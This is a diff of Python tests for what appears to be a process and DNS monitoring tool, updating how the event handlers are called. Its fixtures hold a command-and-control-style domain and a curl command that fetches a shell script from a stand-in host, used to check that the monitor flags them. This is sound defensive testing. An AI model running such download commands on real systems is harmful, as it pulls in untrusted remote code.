@@ -126,12 +126,12 @@ def test_dns_fora_da_janela_nao_toca_a_arvore():
     ev = _EvNome(300, _consulta(b"c2.exemplo.test"))
     m.backend = _backend_falso(ev)
     m.em_janela = False
-    m._handle_dns_event(0, None, 0)
+    m._handle_dns_event(ev)
     assert m.tree.nodes[300].dns_queries == []
     regs = m.vigilancia.recolher("continuo")["registros"]
     assert [(r["tipo"], r["arquivo"]) for r in regs] == [("Q", "c2.exemplo.test")]
     m.em_janela = True
-    m._handle_dns_event(0, None, 0)
+    m._handle_dns_event(ev)
     assert m.tree.nodes[300].dns_queries == ["c2.exemplo.test"]
 
 
@@ -140,7 +140,7 @@ def test_dns_fora_da_janela_no_hibrido_nao_vira_registro():
     ev = _EvNome(300, _consulta(b"a.b"))
     m.backend = _backend_falso(ev)
     m.em_janela = False
-    m._handle_dns_event(0, None, 0)
+    m._handle_dns_event(ev)
     assert m.vigilancia.recolher("hibrido")["registros"] == []
 
 
@@ -301,7 +301,7 @@ def test_argumentos_tardios_passam_pelas_heuristicas_uma_vez():
     m.em_janela = True
     no = m.tree.nodes[300]
     no._exec_caminho = "/usr/bin/curl"
-    m._handle_args_event(0, None, 0)
+    m._handle_args_event(ev)
     assert no.cmd == "/usr/bin/curl -s http://x.test/a.sh"
     assert "NET_TOOL" in no.context_tags
     score = no.anomaly_score
